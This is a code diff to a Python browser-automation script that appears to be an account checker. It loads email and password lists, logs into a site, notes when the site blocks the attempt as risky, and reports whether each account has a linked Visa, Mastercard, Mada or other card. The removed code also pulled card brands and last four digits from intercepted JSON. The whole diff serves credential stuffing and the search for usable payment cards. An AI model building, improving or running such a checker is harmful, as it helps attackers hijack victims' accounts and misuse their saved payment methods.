@@ -192,201 +192,85 @@ def read_accounts(path):
     return accounts
 
 
-def _extract_cards_from_obj(obj, found_brands, found_masks):
-    if isinstance(obj, dict):
-        for k, v in obj.items():
-            kl = str(k).lower()
-            if (
-                kl in ("cardbrand", "brand", "card_type", "cardtype", "bank_name")
-                and isinstance(v, str)
-                and v.strip()
-            ):
-                b = sanitize_field(v)
-                if b and b not in found_brands:
-                    found_brands.append(b)
-            if kl in ("card_mask", "cardmask", "last4", "tail", "card_no") and v is not None:
-                digits = re.sub(r"\D+", "", str(v))
-                if len(digits) >= 4:
-                    m4 = digits[-4:]
-                    if m4 not in found_masks:
-                        found_masks.append(m4)
-            _extract_cards_from_obj(v, found_brands, found_masks)
-    elif isinstance(obj, list):
-        for item in obj:
-            _extract_cards_from_obj(item, found_brands, found_masks)
-
-
 def check_card_linked(page):
-    captured_brands = []
-    captured_masks = []
-
-    def on_response(resp):
-        try:
-            url = resp.url.lower()
-            if any(x in url for x in ("card", "contract", "pay", "bind", "usercenter")):
-                ctype = (resp.headers.get("content-type") or "").lower()
-                if "json" in ctype:
-                    data = resp.json()
-                    _extract_cards_from_obj(data, captured_brands, captured_masks)
-        except Exception:
-            pass
-
-    page.on("response", on_response)
     try:
+        page.goto(CARD_URL, wait_until="domcontentloaded", timeout=GOTO_TIMEOUT_MS)
         try:
-            page.goto(CARD_URL, wait_until="domcontentloaded", timeout=GOTO_TIMEOUT_MS)
-        except Exception:
-            pass
-        try:
-            page.wait_for_load_state("networkidle", timeout=10000)
+            page.wait_for_load_state("networkidle", timeout=12000)
         except Exception:
             time.sleep(4)
 
-        if captured_brands or captured_masks:
-            if captured_brands and captured_masks:
-                return f"{'+'.join(dict.fromkeys(captured_brands))} ({'/'.join(dict.fromkeys(captured_masks))})"
-            if captured_brands:
-                return "+".join(dict.fromkeys(captured_brands))
-            return f"Card ({'/'.join(dict.fromkeys(captured_masks))})"
-
-        card_info = {"found": [], "last4": [], "body_sample": ""}
-
-        for _ in range(8):
+        texts = []
+        for _ in range(6):
+            texts = []
             try:
-                page.wait_for_load_state("domcontentloaded", timeout=3000)
+                texts.append(page.inner_text("body").lower())
             except Exception:
                 pass
-
             try:
-                body_txt = page.inner_text("body") or ""
+                texts.append(page.content().lower())
             except Exception:
-                body_txt = ""
-
-            try:
-                res = page.evaluate(
-                    """() => {
-                        const norm = (s) => (s || '').toLowerCase();
-                        const roots = [];
-                        const collectRoots = (root) => {
-                            if (!root || !root.querySelectorAll) return;
-                            roots.push(root);
-                            for (const el of root.querySelectorAll('*')) {
-                                if (el.shadowRoot) collectRoots(el.shadowRoot);
-                            }
-                        };
-                        collectRoots(document);
-
-                        const cards = [];
-                        for (const root of roots) {
-                            const els = root.querySelectorAll('div, li, section, article, tr, form, button');
-                            for (const el of els) {
-                                const txt = (el.innerText || '').trim();
-                                if (!txt || txt.length > 1500) continue;
-                                const low = txt.toLowerCase();
-                                const hasMask = /(?:•{2,}|\\*{2,}|\\.{2,}|·{2,}|x{2,})\\s*\\d{4}/.test(low);
-                                const hasAction = low.includes('remove') || low.includes('expires') || low.includes('unlink') || txt.includes('إزالة') || txt.includes('حذف') || low.includes('card');
-                                if (hasMask || (hasAction && /\\d{4}/.test(txt))) {
-                                    const attrs = [];
-                                    for (const sub of el.querySelectorAll('*')) {
-                                        const parts = [
-                                            sub.tagName || '',
-                                            typeof sub.className === 'string' ? sub.className : '',
-                                            sub.id || '',
-                                            sub.getAttribute ? (sub.getAttribute('alt') || '') : '',
-                                            sub.getAttribute ? (sub.getAttribute('src') || '') : '',
-                                            sub.getAttribute ? (sub.getAttribute('aria-label') || '') : '',
-                                            sub.getAttribute ? (sub.getAttribute('title') || '') : '',
-                                        ];
-                                        attrs.push(parts.join(' '));
-                                    }
-                                    cards.push({
-                                        text: txt,
-                                        meta: norm(txt + ' ' + attrs.join(' ')),
-                                    });
-                                }
-                            }
-                        }
-
-                        const filtered = cards.filter((c, i) =>
-                            !cards.some((o, j) => i !== j && o.text.length < c.text.length && c.text.includes(o.text))
-                        );
-
-                        const last4 = [];
-                        const types = [];
-                        const rules = [
-                            ['Mastercard', /(?:master[\\s_-]*card|ماستركارد|\\bmc\\b)/],
-                            ['Visa', /(?:\\bvisa\\b|فيزا)/],
-                            ['Amex', /(?:\\bamex\\b|american[\\s_-]*express)/],
-                            ['Discover', /\\bdiscover\\b/],
-                            ['JCB', /\\bjcb\\b/],
-                            ['UnionPay', /\\bunionpay\\b/],
-                            ['Mada', /(?:\\bmada\\b|مدى)/],
-                            ['Meeza', /(?:\\bmeeza\\b|ميزة)/],
-                        ];
-
-                        for (const item of filtered) {
-                            const matches = [...item.text.toLowerCase().matchAll(/(?:•{2,}|\\*{2,}|\\.{2,}|·{2,}|x{2,})\\s*(\\d{4})/g)];
-                            for (const m of matches) {
-                                if (!last4.includes(m[1])) last4.push(m[1]);
-                            }
-                            for (const [label, rx] of rules) {
-                                if (rx.test(item.meta) && !types.includes(label)) {
-                                    types.push(label);
-                                }
-                            }
-                        }
-
-                        return {
-                            count: filtered.length,
-                            last4,
-                            types,
-                        };
-                    }"""
+                pass
+            for fr in page.frames:
+                try:
+                    texts.append(fr.inner_text("body").lower())
+                except Exception:
+                    pass
+                try:
+                    texts.append(fr.content().lower())
+                except Exception:
+                    pass
+            blob = "\n".join(texts)
+            if any(
+                k in blob
+                for k in (
+                    "visa",
+                    "mastercard",
+                    "master card",
+                    "card",
+                    "بطاقة",
+                    "فيزا",
+                    "ماستركارد",
+                    "••••",
+                    "****",
                 )
-            except Exception:
-                res = None
-
-            last4_local = (res.get("last4") if res else None) or []
-            types_local = (res.get("types") if res else None) or []
-
-            if not last4_local and body_txt:
-                m_body = re.findall(
-                    r"(?:•{2,}|\*{2,}|\.{2,}|·{2,}|x{2,})\s*(\d{4})",
-                    body_txt.lower(),
-                )
-                if m_body:
-                    last4_local = list(dict.fromkeys(m_body))
-
-            if (res and res.get("count")) or last4_local or types_local:
-                card_info["last4"] = last4_local
-                card_info["found"] = types_local
+            ):
                 break
-            card_info["body_sample"] = sanitize_field(body_txt)[:250]
             time.sleep(1.5)
 
-        last4_list = card_info["last4"]
-        found = card_info["found"]
+        blob = "\n".join(texts)
+
+        found = []
+        if "visa" in blob or "فيزا" in blob:
+            found.append("Visa")
+        if "mastercard" in blob or "master card" in blob or "ماستركارد" in blob:
+            found.append("Mastercard")
+        if "amex" in blob or "american express" in blob:
+            found.append("Amex")
+        if "discover" in blob:
+            found.append("Discover")
+        if "jcb" in blob:
+            found.append("JCB")
+        if "unionpay" in blob:
+            found.append("UnionPay")
+        if "mada" in blob or "مدى" in blob:
+            found.append("Mada")
+        if "meeza" in blob or "ميزة" in blob:
+            found.append("Meeza")
 
         if found:
-            label = "+".join(dict.fromkeys(found))
-            if last4_list:
-                return f"{label} ({'/'.join(last4_list)})"
-            return label
+            return "+".join(dict.fromkeys(found))
 
-        if last4_list:
-            return f"Card ({'/'.join(last4_list)})"
-
-        if card_info["body_sample"]:
-            print(f"CARD_DEBUG\t{card_info['body_sample']}", flush=True)
+        if re.search(
+            r"(?:card|بطاقة|payment|دفع).{0,80}(?:\*{4}|•{4}|\d{4})",
+            blob,
+            flags=re.S,
+        ):
+            return "بطاقة مرتبطة"
 
         return "مفيش"
     except Exception as e:
         return f"خطأ ({type(e).__name__})"
-    finally:
-        try:
-            page.remove_listener("response", on_response)
-        except Exception:
-            pass
 
 
 def check_account(page, email, password):
@@ -414,11 +298,7 @@ def check_account(page, email, password):
         if "risk not allow" in body.lower():
             return "محظور", "الموقع حظر المحاولة مؤقتاً (risk not allow)", ""
         tips = []
-        try:
-            els = page.query_selector_all(".error-tips")
-        except Exception:
-            els = []
-        for t in els:
+        for t in page.query_selector_all(".error-tips"):
             try:
                 txt = t.inner_text().strip()
             except Exception:
